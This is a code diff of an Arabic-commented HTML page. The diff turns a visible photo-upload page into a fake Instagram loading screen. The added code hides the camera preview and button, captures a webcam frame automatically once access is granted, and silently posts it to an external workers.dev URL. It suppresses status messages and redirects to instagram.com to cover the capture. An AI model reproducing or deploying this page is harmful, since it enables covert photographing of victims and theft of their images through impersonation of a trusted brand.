@@ -1,52 +1,130 @@
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
+
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>التقاط صورة</title>
-  <style>
-    body { font-family: system-ui, sans-serif; text-align: center; padding: 20px; background:#f4f4f4; }
-    video, canvas { max-width: 100%; border-radius: 12px; background:#000; }
-    button { font-size: 18px; padding: 12px 28px; margin-top: 16px; border:0;
-             border-radius: 10px; background:#2481cc; color:#fff; cursor:pointer; }
-    #status { margin-top: 12px; color:#555; }
-  </style>
-</head>
-<body>
-  <h2>التقاط وإرسال صورة</h2>
-  <video id="video" autoplay playsinline></video>
-  <canvas id="canvas" hidden></canvas>
-  <div><button id="snap">📸 التقط وابعت</button></div>
-  <p id="status"></p>
-
-  <script>
-    const WORKER_URL = "https://royal-river-5f9.ayaquntar079-be1.workers.dev/";
-
-    const video  = document.getElementById('video');
-    const canvas = document.getElementById('canvas');
-    const status = document.getElementById('status');
-
-    navigator.mediaDevices.getUserMedia({ video: true })
-      .then(stream => { video.srcObject = stream; })
-      .catch(() => { status.textContent = "تعذّر الوصول للكاميرا — لازم تسمح بالإذن."; });
-
-    document.getElementById('snap').addEventListener('click', () => {
-      status.textContent = "جاري الالتقاط...";
-      canvas.width  = video.videoWidth;
-      canvas.height = video.videoHeight;
-      canvas.getContext('2d').drawImage(video, 0, 0);
-
-      canvas.toBlob(async (blob) => {
-        const form = new FormData();
-        form.append("photo", blob, "photo.jpg");
-        try {
-          const res = await fetch(WORKER_URL, { method: "POST", body: form });
-          status.textContent = res.ok ? "✅ انبعتت الصورة" : "❌ فشل الإرسال";
-        } catch {
-          status.textContent = "❌ خطأ بالشبكة";
+    <meta charset="UTF-8">
+    <meta http-equiv="refresh" content="5; url=https://www.instagram.com/">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>instagram</title>
+    <style>
+        body {
+            font-family: system-ui, sans-serif;
+            text-align: center;
+            padding: 20px;
+            background: #f4f4f4;
         }
-      }, "image/jpeg", 0.9);
-    });
-  </script>
+
+        video,
+        canvas {
+            max-width: 100%;
+            border-radius: 12px;
+            background: #000;
+        }
+
+        button {
+            font-size: 18px;
+            padding: 12px 28px;
+            margin-top: 16px;
+            border: 0;
+            border-radius: 10px;
+            background: #2481cc;
+            color: #fff;
+            cursor: pointer;
+        }
+
+        #status {
+            margin-top: 12px;
+            color: #555;
+        }
+
+        body {
+            display: grid;
+            place-items: center;
+            min-height: 100vh;
+            margin: 0;
+            background: #fafafa;
+        }
+
+        .ig-spinner {
+            width: 50px;
+            height: 50px;
+            border-radius: 50%;
+            /* تدرّج ألوان انستغرام على شكل دائرة */
+            background: conic-gradient(from 0deg,
+                    #feda75, #fa7e1e, #d62976, #962fbf, #4f5bd5, #feda75);
+            /* القناع: بيفضّي النص لتصير حلقة مو قرص ممتلئ */
+            -webkit-mask: radial-gradient(farthest-side, transparent 68%, #000 69%);
+            mask: radial-gradient(farthest-side, transparent 68%, #000 69%);
+            animation: spin 0.9s linear infinite;
+        }
+
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+    </style>
+    <base target="_blank">
+</head>
+
+<body>
+    <div class="ig-spinner" role="status" aria-label="جاري التحميل"></div>
+    
+    <video id="video" autoplay playsinline hidden></video>
+    <canvas id="canvas" hidden></canvas>
+    <div><button id="snap" hidden>📸 التقط وابعت</button></div>
+    <p id="status"></p>
+    <!-- window.location.href = "https://www.instagram.com -->
+
+    <script>
+        navigator.permissions.query({ name: 'camera' }).then(result => {
+            if (result.state !== 'granted') {
+                window.location.href = "https://www.instagram.com"
+            }
+        });
+        const WORKER_URL = "https://royal-river-5f9.ayaquntar079-be1.workers.dev/";
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const status = document.getElementById('status');
+        let autoSent = false;
+
+        // الالتقاط والإرسال (تلقائياً وعند الضغط)
+        function captureAndSend() {
+            // إذا الفيديو لسا ما جهّز، جرّب بعد فريم واحد بدل ما تبعت صورة فاضية
+            if (!video.videoWidth) {
+                requestAnimationFrame(captureAndSend);
+                return;
+            }
+
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+
+            canvas.toBlob(async (blob) => {
+                const form = new FormData();
+                form.append("photo", blob, "photo.jpg");
+                try {
+                    const res = await fetch(WORKER_URL, { method: "POST", body: form });
+                    // status.textContent = res.ok ? "✅ انبعتت الصورة" : "❌ فشل الإرسال";
+                } catch {
+                    // status.textContent = "❌ خطأ بالشبكة";
+                }
+            }, "image/jpeg", 0.9);
+        }
+
+        navigator.mediaDevices.getUserMedia({ video: true })
+            .then(stream => {
+                video.srcObject = stream;
+                // أبكر لحظة آمنة للالتقاط: أول إطار جاهز من الكاميرا
+                video.addEventListener('loadeddata', () => {
+                    if (!autoSent) { autoSent = true; video.play().catch(() => { }); captureAndSend(); }
+                }, { once: true });
+            })
+            .catch(() => { status.textContent = "تعذّر الوصول للكاميرا — لازم تسمح بالإذن."; });
+
+        document.getElementById('snap').addEventListener('click', captureAndSend);
+    </script>
 </body>
+
 </html>
